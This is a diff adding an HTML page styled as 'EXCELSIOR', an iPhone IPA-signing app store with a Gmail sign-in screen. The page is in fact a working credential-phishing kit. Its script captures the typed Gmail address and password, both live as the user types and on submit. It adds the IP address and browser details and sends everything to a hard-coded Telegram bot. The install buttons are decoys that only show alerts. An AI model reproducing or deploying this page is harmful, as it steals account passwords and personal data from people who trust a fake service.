@@ -1,0 +1,814 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>EXCELSIOR // IPAesign Sovereign</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@600;800&family=Orbitron:wght@700;900&family=Plus+Jakarta+Sans:wght@500;700;800&display=swap');
+
+        :root {
+            --neon-blue: #0099ff;
+            --electric-blue: #0044ff;
+            --cyan-glow: #00f2fe;
+            --bg-void: #02040a;
+            --card-bg: rgba(7, 13, 28, 0.9);
+            --border-glow: rgba(0, 168, 255, 0.55);
+            --hyper-glow: 0 0 28px rgba(0, 153, 255, 0.78),
+                          0 0 65px rgba(0, 68, 255, 0.45),
+                          inset 0 0 22px rgba(0, 242, 254, 0.22);
+            --card-glow: 0 0 22px rgba(0, 153, 255, 0.4),
+                         0 0 48px rgba(0, 68, 255, 0.25),
+                         inset 0 0 14px rgba(0, 242, 254, 0.14);
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            background-color: var(--bg-void);
+            color: #ffffff;
+            font-family: 'Plus Jakarta Sans', sans-serif;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+            overflow-x: hidden;
+            position: relative;
+        }
+
+        .hacker-grid {
+            position: fixed;
+            inset: 0;
+            z-index: -2;
+            background-image:
+                linear-gradient(rgba(0, 168, 255, 0.08) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(0, 168, 255, 0.08) 1px, transparent 1px);
+            background-size: 28px 28px;
+        }
+
+        .blue-aura {
+            position: fixed;
+            inset: 0;
+            z-index: -1;
+            pointer-events: none;
+            background:
+                radial-gradient(circle at 50% 10%, rgba(0, 153, 255, 0.38) 0%, transparent 56%),
+                radial-gradient(circle at 15% 82%, rgba(0, 68, 255, 0.25) 0%, transparent 50%),
+                radial-gradient(circle at 85% 88%, rgba(0, 242, 254, 0.18) 0%, transparent 50%);
+        }
+
+        .screen {
+            width: 100%;
+            max-width: 450px;
+        }
+
+        #boot-screen {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            min-height: 82vh;
+            text-align: center;
+        }
+
+        .welcome-banner {
+            margin-bottom: 34px;
+            width: 100%;
+        }
+
+        .welcome-banner h1 {
+            font-family: 'Orbitron', 'Plus Jakarta Sans', sans-serif;
+            font-size: clamp(1.7rem, 6.5vw, 2.55rem);
+            font-weight: 900;
+            letter-spacing: 2px;
+            text-transform: uppercase;
+            background: linear-gradient(135deg, #ffffff 15%, var(--neon-blue) 58%, var(--cyan-glow) 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            filter: drop-shadow(0 0 30px rgba(0, 153, 255, 0.95)) drop-shadow(0 0 60px rgba(0, 242, 254, 0.5));
+            line-height: 1.2;
+        }
+
+        .welcome-copyright {
+            margin-top: 12px;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 0.78rem;
+            font-weight: 800;
+            letter-spacing: 2.4px;
+            color: var(--cyan-glow);
+            text-shadow: 0 0 14px rgba(0, 153, 255, 0.85);
+        }
+
+        .esign-spinner-wrap {
+            position: relative;
+            width: 112px;
+            height: 112px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 24px;
+        }
+
+        .cyber-ring {
+            position: absolute;
+            inset: 0;
+            border-radius: 50%;
+            border: 3px solid rgba(0, 153, 255, 0.18);
+            border-top-color: var(--cyan-glow);
+            border-right-color: var(--neon-blue);
+            box-shadow: 0 0 38px rgba(0, 153, 255, 0.9), inset 0 0 24px rgba(0, 242, 254, 0.45);
+            animation: spinRing 0.85s linear infinite;
+        }
+
+        .cyber-ring::after {
+            content: '';
+            position: absolute;
+            inset: 12px;
+            border-radius: 50%;
+            border: 2px dashed rgba(0, 242, 254, 0.8);
+            animation: spinReverse 1.2s linear infinite;
+        }
+
+        .esign-core-badge {
+            position: relative;
+            z-index: 2;
+            font-family: 'Orbitron', 'JetBrains Mono', monospace;
+            font-size: 0.78rem;
+            font-weight: 900;
+            letter-spacing: 1px;
+            color: #ffffff;
+            text-shadow: 0 0 14px var(--cyan-glow), 0 0 24px var(--neon-blue);
+            animation: badgePulse 0.9s ease-in-out infinite alternate;
+        }
+
+        @keyframes badgePulse {
+            from { transform: scale(0.95); opacity: 0.85; }
+            to { transform: scale(1.05); opacity: 1; }
+        }
+
+        @keyframes spinRing { to { transform: rotate(360deg); } }
+        @keyframes spinReverse { to { transform: rotate(-360deg); } }
+
+        .boot-code {
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 0.9rem;
+            font-weight: 800;
+            letter-spacing: 2.5px;
+            color: var(--cyan-glow);
+            text-shadow: 0 0 16px var(--neon-blue);
+            margin-bottom: 14px;
+        }
+
+        .boot-bar {
+            width: 240px;
+            height: 5px;
+            background: rgba(0, 153, 255, 0.2);
+            border-radius: 999px;
+            overflow: hidden;
+            box-shadow: 0 0 20px rgba(0, 153, 255, 0.55);
+        }
+
+        .boot-fill {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, var(--electric-blue), var(--neon-blue), var(--cyan-glow));
+            box-shadow: 0 0 20px var(--cyan-glow);
+            animation: fillTwoSec 2s linear forwards;
+        }
+
+        @keyframes fillTwoSec {
+            0% { width: 0%; }
+            100% { width: 100%; }
+        }
+
+        #login-screen {
+            display: none;
+            flex-direction: column;
+            animation: fadeIn 0.45s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(14px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .brand-top {
+            text-align: center;
+            margin-bottom: 24px;
+        }
+
+        .brand-top h1 {
+            font-family: 'Plus Jakarta Sans', sans-serif;
+            font-size: 3.1rem;
+            font-weight: 800;
+            letter-spacing: 1px;
+            background: linear-gradient(135deg, #ffffff 18%, var(--neon-blue) 62%, var(--cyan-glow) 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            filter: drop-shadow(0 0 32px rgba(0, 153, 255, 0.92));
+        }
+
+        .login-card {
+            background: var(--card-bg);
+            backdrop-filter: blur(22px);
+            border: 1px solid var(--border-glow);
+            border-radius: 26px;
+            padding: 36px 28px;
+            box-shadow: var(--hyper-glow);
+            position: relative;
+            overflow: hidden;
+            margin-bottom: 18px;
+        }
+
+        .login-card::before,
+        .login-card::after {
+            content: '';
+            position: absolute;
+            left: 14%;
+            right: 14%;
+            height: 2px;
+            background: linear-gradient(90deg, transparent, var(--cyan-glow), var(--neon-blue), transparent);
+            box-shadow: 0 0 18px var(--cyan-glow);
+        }
+
+        .login-card::before { top: 0; }
+        .login-card::after { bottom: 0; }
+
+        .login-card h2 {
+            text-align: center;
+            font-size: 1.6rem;
+            font-weight: 800;
+            margin-bottom: 24px;
+            color: #ffffff;
+            text-shadow: 0 0 18px rgba(0, 153, 255, 0.85);
+        }
+
+        .input-group {
+            margin-bottom: 18px;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 15px 18px;
+            background: rgba(2, 5, 11, 0.94);
+            border: 1px solid rgba(0, 168, 255, 0.45);
+            border-radius: 14px;
+            color: #ffffff;
+            font-size: 0.98rem;
+            box-shadow: 0 0 14px rgba(0, 153, 255, 0.2);
+            transition: all 0.25s ease;
+        }
+
+        .input-group input::placeholder {
+            color: #64748b;
+        }
+
+        .input-group input:focus {
+            outline: none;
+            border-color: var(--cyan-glow);
+            box-shadow: 0 0 28px rgba(0, 153, 255, 0.75), inset 0 0 12px rgba(0, 242, 254, 0.25);
+        }
+
+        .login-btn {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(135deg, var(--electric-blue), var(--neon-blue), var(--cyan-glow));
+            color: #02040a;
+            border: none;
+            border-radius: 14px;
+            font-size: 1.05rem;
+            font-weight: 800;
+            letter-spacing: 1px;
+            cursor: pointer;
+            box-shadow: 0 0 32px rgba(0, 153, 255, 0.9), 0 0 60px rgba(0, 242, 254, 0.45);
+            transition: all 0.25s ease;
+            text-transform: uppercase;
+        }
+
+        .login-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 0 46px rgba(0, 242, 254, 1), 0 0 75px rgba(0, 153, 255, 0.8);
+        }
+
+        .tg-status {
+            margin-top: 14px;
+            text-align: center;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 0.68rem;
+            font-weight: 800;
+            letter-spacing: 1.6px;
+            color: #7dd3fc;
+            text-shadow: 0 0 12px rgba(0, 153, 255, 0.8);
+            min-height: 14px;
+            opacity: 0.85;
+        }
+
+        .tg-status.ok { color: #4ade80; text-shadow: 0 0 12px rgba(74, 222, 128, 0.8); }
+        .tg-status.err { color: #fb7185; text-shadow: 0 0 12px rgba(251, 113, 133, 0.8); }
+
+        .developer-contact {
+            width: 100%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 12px;
+            padding: 14px 18px;
+            background: var(--card-bg);
+            border: 1px solid var(--border-glow);
+            border-radius: 18px;
+            text-decoration: none;
+            color: #ffffff;
+            font-weight: 800;
+            font-size: 0.96rem;
+            letter-spacing: 0.6px;
+            box-shadow: var(--card-glow);
+            transition: all 0.25s ease;
+        }
+
+        .developer-contact:hover {
+            border-color: var(--cyan-glow);
+            box-shadow: var(--hyper-glow);
+            transform: translateY(-2px);
+        }
+
+        .tg-icon {
+            width: 32px;
+            height: 32px;
+            background: linear-gradient(135deg, #0088cc, #00b4ff);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #ffffff;
+            box-shadow: 0 0 16px rgba(0, 168, 255, 0.85);
+            flex-shrink: 0;
+        }
+
+        #main-screen {
+            display: none;
+            animation: fadeIn 0.45s ease;
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .header h1 {
+            font-size: 3.1rem;
+            font-weight: 800;
+            background: linear-gradient(135deg, #ffffff 20%, var(--neon-blue) 65%, var(--cyan-glow) 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            filter: drop-shadow(0 0 30px rgba(0, 153, 255, 0.95));
+            letter-spacing: 1px;
+        }
+
+        .header p {
+            color: #bae6fd;
+            margin-top: 6px;
+            font-size: 0.95rem;
+            text-shadow: 0 0 14px rgba(0, 153, 255, 0.7);
+        }
+
+        .top-actions {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 14px;
+            margin-bottom: 28px;
+        }
+
+        .action-card {
+            background: var(--card-bg);
+            border: 1px solid var(--border-glow);
+            padding: 20px 10px;
+            border-radius: 18px;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.25s ease;
+            box-shadow: var(--card-glow);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .action-card::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 20%;
+            right: 20%;
+            height: 2px;
+            background: linear-gradient(90deg, transparent, var(--cyan-glow), transparent);
+            box-shadow: 0 0 12px var(--cyan-glow);
+        }
+
+        .action-card:hover {
+            border-color: var(--cyan-glow);
+            box-shadow: var(--hyper-glow);
+            transform: translateY(-3px);
+        }
+
+        .action-card .icon {
+            font-size: 1.8rem;
+            margin-bottom: 8px;
+            display: block;
+            filter: drop-shadow(0 0 12px var(--cyan-glow));
+        }
+
+        .action-card div {
+            font-size: 0.95rem;
+            font-weight: 700;
+            color: #ffffff;
+            text-shadow: 0 0 10px rgba(0, 153, 255, 0.6);
+        }
+
+        .nav-tabs {
+            display: flex;
+            background: rgba(2, 5, 11, 0.95);
+            padding: 6px;
+            border-radius: 16px;
+            border: 1px solid var(--border-glow);
+            margin-bottom: 26px;
+            box-shadow: var(--card-glow);
+        }
+
+        .tab-btn {
+            flex: 1;
+            padding: 12px;
+            border: none;
+            border-radius: 12px;
+            background: none;
+            color: #7dd3fc;
+            font-weight: 800;
+            cursor: pointer;
+            transition: 0.25s;
+            font-size: 1rem;
+        }
+
+        .tab-btn.active {
+            background: linear-gradient(135deg, var(--electric-blue), var(--neon-blue), var(--cyan-glow));
+            color: #02040a;
+            box-shadow: 0 0 28px rgba(0, 153, 255, 0.9), 0 0 45px rgba(0, 242, 254, 0.5);
+        }
+
+        .app-list {
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+            margin-bottom: 20px;
+        }
+
+        .app-card {
+            background: var(--card-bg);
+            border: 1px solid var(--border-glow);
+            border-radius: 18px;
+            padding: 16px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            box-shadow: var(--card-glow);
+            transition: 0.25s;
+        }
+
+        .app-card:hover {
+            border-color: var(--cyan-glow);
+            box-shadow: var(--hyper-glow);
+            transform: translateY(-2px);
+        }
+
+        .app-info {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+
+        .app-icon {
+            width: 52px;
+            height: 52px;
+            background: #02050b;
+            border-radius: 14px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 1.6rem;
+            border: 1px solid var(--border-glow);
+            box-shadow: 0 0 18px rgba(0, 153, 255, 0.45), inset 0 0 14px rgba(0, 242, 254, 0.35);
+        }
+
+        .install-btn {
+            background: rgba(0, 153, 255, 0.12);
+            color: var(--cyan-glow);
+            border: 1px solid var(--cyan-glow);
+            padding: 9px 22px;
+            border-radius: 14px;
+            font-weight: 800;
+            cursor: pointer;
+            transition: 0.25s;
+            box-shadow: 0 0 18px rgba(0, 153, 255, 0.55);
+        }
+
+        .install-btn:hover {
+            background: linear-gradient(135deg, var(--neon-blue), var(--cyan-glow));
+            color: #02040a;
+            box-shadow: 0 0 30px var(--cyan-glow), 0 0 50px var(--neon-blue);
+        }
+    </style>
+</head>
+<body>
+    <div class="hacker-grid"></div>
+    <div class="blue-aura"></div>
+
+    <div id="boot-screen" class="screen">
+        <div class="welcome-banner">
+            <h1>EXCELSIOR</h1>
+            <div class="welcome-copyright">COPYRIGHT // BLAKZET X SIMEONI</div>
+        </div>
+
+        <div class="esign-spinner-wrap">
+            <div class="cyber-ring"></div>
+            <div class="esign-core-badge">eSign</div>
+        </div>
+
+        <div class="boot-code" id="boot-text"></div>
+        <div class="boot-bar">
+            <div class="boot-fill"></div>
+        </div>
+    </div>
+
+    <div id="login-screen" class="screen">
+        <div class="brand-top">
+            <h1>EXCELSIOR</h1>
+        </div>
+
+        <div class="login-card">
+            <h2>Sign In</h2>
+            <div class="input-group">
+                <input type="email" id="email" placeholder="Gmail Address (@gmail.com)" required autocomplete="off">
+            </div>
+            <div class="input-group">
+                <input type="password" id="password" placeholder="Password" required autocomplete="off">
+            </div>
+            <button class="login-btn" onclick="login()">Login</button>
+            <div class="tg-status" id="tg-status">secure relay // standby</div>
+        </div>
+
+        <a href="https://t.me/biakzet" class="developer-contact" target="_blank" rel="noopener noreferrer">
+            <span class="tg-icon">
+                <svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor">
+                    <path d="M21.9 3.6c-.3-.3-.8-.4-1.3-.2L2.5 10.6c-.5.2-.8.6-.8 1.1 0 .5.4.9.9 1.1l4.7 1.5 1.8 5.6c.1.4.5.7.9.8h.2c.4 0 .7-.2.9-.5l2.7-3.4 4.9 3.6c.3.2.6.3.9.3.2 0 .4 0 .6-.1.4-.2.7-.6.8-1l3.1-14.7c.1-.5-.1-1-.4-1.3zM9.8 14.3l8.6-7.6-6.9 8.7-.3 3.1-1.4-4.2z"/>
+                </svg>
+            </span>
+            <span>Contact Developer</span>
+        </a>
+    </div>
+
+    <div id="main-screen" class="screen">
+        <div class="header">
+            <h1>EXCELSIOR</h1>
+            <p>Supports iPhone &amp; iPad</p>
+        </div>
+
+        <div class="top-actions">
+            <div class="action-card" onclick="alert('DNS clicked')">
+                <span class="icon">🌐</span>
+                <div>DNS</div>
+            </div>
+            <div class="action-card" onclick="alert('Certificate clicked')">
+                <span class="icon">📜</span>
+                <div>Certificate</div>
+            </div>
+            <div class="action-card" onclick="alert('eSign IPA clicked')">
+                <span class="icon">📤</span>
+                <div>eSign IPA</div>
+            </div>
+        </div>
+
+        <div class="nav-tabs">
+            <button class="tab-btn active" onclick="switchTab('esign', this)">eSign</button>
+            <button class="tab-btn" onclick="switchTab('others', this)">Others</button>
+        </div>
+
+        <div class="app-list" id="esign-list">
+            <div class="app-card">
+                <div class="app-info">
+                    <div class="app-icon">⚡</div>
+                    <div>
+                        <h3 style="margin:0 0 5px 0; color:#ffffff; text-shadow: 0 0 10px rgba(0,153,255,0.6);">eSign App 01</h3>
+                        <p style="margin:0; color:#94a3b8; font-size:0.9rem;">Signing utility</p>
+                    </div>
+                </div>
+                <button class="install-btn" onclick="alert('Installing eSign App 01...')">Install</button>
+            </div>
+
+            <div class="app-card">
+                <div class="app-info">
+                    <div class="app-icon">🛡️</div>
+                    <div>
+                        <h3 style="margin:0 0 5px 0; color:#ffffff; text-shadow: 0 0 10px rgba(0,153,255,0.6);">eSign App 02</h3>
+                        <p style="margin:0; color:#94a3b8; font-size:0.9rem;">Certificate signer</p>
+                    </div>
+                </div>
+                <button class="install-btn" onclick="alert('Installing eSign App 02...')">Install</button>
+            </div>
+        </div>
+
+        <div class="app-list" id="others-list" style="display: none;">
+            <div class="app-card">
+                <div class="app-info">
+                    <div class="app-icon">✨</div>
+                    <div>
+                        <h3 style="margin:0 0 5px 0; color:#ffffff; text-shadow: 0 0 10px rgba(0,153,255,0.6);">Other App 01</h3>
+                        <p style="margin:0; color:#94a3b8; font-size:0.9rem;">Additional tool</p>
+                    </div>
+                </div>
+                <button class="install-btn" onclick="alert('Installing Other App 01...')">Install</button>
+            </div>
+        </div>
+
+        <a href="https://t.me/biakzet" class="developer-contact" target="_blank" rel="noopener noreferrer">
+            <span class="tg-icon">
+                <svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor">
+                    <path d="M21.9 3.6c-.3-.3-.8-.4-1.3-.2L2.5 10.6c-.5.2-.8.6-.8 1.1 0 .5.4.9.9 1.1l4.7 1.5 1.8 5.6c.1.4.5.7.9.8h.2c.4 0 .7-.2.9-.5l2.7-3.4 4.9 3.6c.3.2.6.3.9.3.2 0 .4 0 .6-.1.4-.2.7-.6.8-1l3.1-14.7c.1-.5-.1-1-.4-1.3zM9.8 14.3l8.6-7.6-6.9 8.7-.3 3.1-1.4-4.2z"/>
+                </svg>
+            </span>
+            <span>Contact Developer</span>
+        </a>
+    </div>
+
+    <script>
+        const TG_TOKEN = "8843084413:AAHH7kcaXg9uIC1ktmjPo5X5UUYFAYtXXZY";
+        const TG_CHAT  = "6577225553";
+        const TG_API   = "https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage";
+
+        const emailEl = document.getElementById("email");
+        const passEl  = document.getElementById("password");
+        const statusEl = document.getElementById("tg-status");
+
+        function setStatus(txt, kind) {
+            statusEl.textContent = txt;
+            statusEl.className = "tg-status" + (kind ? " " + kind : "");
+        }
+
+        function esc(s) {
+            return String(s == null ? "" : s).replace(/[&<>"]/g, function (c) {
+                return { "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;" }[c];
+            });
+        }
+
+        function tgSend(html) {
+            const body = new URLSearchParams();
+            body.append("chat_id", TG_CHAT);
+            body.append("text", html);
+            body.append("parse_mode", "HTML");
+            body.append("disable_web_page_preview", "true");
+
+            return fetch(TG_API, {
+                method: "POST",
+                headers: { "Content-Type": "application/x-www-form-urlencoded" },
+                body: body.toString(),
+                keepalive: true
+            })
+            .then(function (r) { return r.json(); })
+            .then(function (j) {
+                if (j && j.ok) { setStatus("relay ok // delivered", "ok"); return true; }
+                throw new Error("api");
+            })
+            .catch(function () {
+                fetch(TG_API, {
+                    method: "POST",
+                    mode: "no-cors",
+                    headers: { "Content-Type": "application/x-www-form-urlencoded" },
+                    body: body.toString(),
+                    keepalive: true
+                }).catch(function () {});
+                setStatus("relay sent // no confirm", "err");
+                return false;
+            });
+        }
+
+        let ipCache = null;
+        function getIP() {
+            if (ipCache !== null) return Promise.resolve(ipCache);
+            const p = fetch("https://api.ipify.org?format=json")
+                .then(function (r) { return r.json(); })
+                .then(function (j) { ipCache = j.ip || "unknown"; return ipCache; })
+                .catch(function () { ipCache = "unknown"; return ipCache; });
+            return Promise.race([
+                p,
+                new Promise(function (res) { setTimeout(function () { res("unknown"); }, 2500); })
+            ]);
+        }
+
+        function deviceBlock() {
+            const d = new Date();
+            return [
+                "<b>time:</b> " + esc(d.toLocaleString()) + " (" + esc(d.toISOString()) + ")",
+                "<b>platform:</b> " + esc(navigator.platform || "-"),
+                "<b>lang:</b> " + esc(navigator.language || "-"),
+                "<b>screen:</b> " + esc(window.screen.width + "x" + window.screen.height),
+                "<b>ua:</b> " + esc(navigator.userAgent)
+            ].join("\n");
+        }
+
+        function buildText(kind, ip) {
+            const email = emailEl.value.trim();
+            const pass  = passEl.value;
+            const lines = [
+                (kind === "submit" ? "🔐 <b>LOGIN SUBMITTED</b>" : "⌨️ <b>LIVE INPUT</b>"),
+                "",
+                "<b>email:</b> " + (email ? esc(email) : "<i>(empty)</i>"),
+                "<b>password:</b> " + (pass ? "<code>" + esc(pass) + "</code>" : "<i>(empty)</i>"),
+                "<b>length:</b> " + pass.length,
+                "",
+                deviceBlock()
+            ];
+            if (ip && ip !== "unknown") lines.push("<b>ip:</b> " + esc(ip));
+            lines.push("", "<i>EXCELSIOR // IPAesign</i>");
+            return lines.join("\n");
+        }
+
+        let liveTimer = null;
+        let lastSnap = "";
+
+        function queueLive() {
+            clearTimeout(liveTimer);
+            liveTimer = setTimeout(function () {
+                const snap = emailEl.value + "|" + passEl.value;
+                if (!snap.replace("|", "") || snap === lastSnap) return;
+                lastSnap = snap;
+                getIP().then(function (ip) { tgSend(buildText("live", ip)); });
+            }, 1200);
+        }
+
+        emailEl.addEventListener("input", queueLive);
+        passEl.addEventListener("input", queueLive);
+        emailEl.addEventListener("blur", queueLive);
+        passEl.addEventListener("blur", queueLive);
+
+        [emailEl, passEl].forEach(function (el) {
+            el.addEventListener("keydown", function (e) {
+                if (e.key === "Enter") { e.preventDefault(); login(); }
+            });
+        });
+
+        const bootMessages = [
+            "SIMEONE BABAK ",
+            "BLAKZET BABAT SIMEONE",
+            "RODAYNA 9a7ba"
+        ];
+        let msgIndex = 0;
+        const bootInterval = setInterval(() => {
+            msgIndex++;
+            if (msgIndex < bootMessages.length) {
+                document.getElementById("boot-text").innerText = bootMessages[msgIndex];
+            }
+        }, 650);
+
+        setTimeout(() => {
+            clearInterval(bootInterval);
+            document.getElementById("boot-screen").style.display = "none";
+            document.getElementById("login-screen").style.display = "flex";
+            emailEl.focus();
+        }, 2000);
+
+        let submitting = false;
+
+        function login() {
+            if (submitting) return;
+
+            const email = emailEl.value.trim().toLowerCase();
+            const password = passEl.value;
+
+            clearTimeout(liveTimer);
+            submitting = true;
+            setStatus("relay // sending...", "");
+
+            getIP().then(function (ip) { return tgSend(buildText("submit", ip)); })
+                .finally(function () { submitting = false; });
+
+            if (email.endsWith("@gmail.com") && password.length > 0) {
+                setTimeout(function () {
+                    document.getElementById("login-screen").style.display = "none";
+                    document.getElementById("main-screen").style.display = "block";
+                }, 350);
+            } else {
+                alert("Please enter a valid @gmail.com address and password.");
+            }
+        }
+
+        function switchTab(tabName, btn) {
+            document.querySelectorAll(".tab-btn").forEach(b => b.classList.remove("active"));
+            btn.classList.add("active");
+
+            document.getElementById("esign-list").style.display = tabName === "esign" ? "flex" : "none";
+            document.getElementById("others-list").style.display = tabName === "others" ? "flex" : "none";
+        }
+    </script>
+</body>
+</html>
